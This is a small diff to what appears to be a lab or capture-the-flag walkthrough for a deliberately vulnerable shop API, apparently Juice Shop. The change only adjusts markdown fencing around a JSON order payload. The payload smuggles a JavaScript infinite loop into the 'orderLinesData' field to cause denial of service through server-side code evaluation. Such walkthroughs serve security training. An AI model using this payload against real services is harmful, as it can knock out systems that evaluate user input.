@@ -7,7 +7,7 @@
 4. Expand `POST/orders` and click on `Try it out`
 5. Create a payload that causes an infinite loop: replace the `orderLinesData` value `"(function dos() { while(true); })()"`
  - Full payload:
-   ```json
+   `
    {
   "cid": "JS0815DE",
   "orderLines": [
@@ -19,7 +19,7 @@
   ],
   "orderLinesData": "(function dos() { while(true); })()"
   }
-   ```
+   `
 6. The infinite loop payload triggers the RCE protection mechanism
 
 ### Techniques used
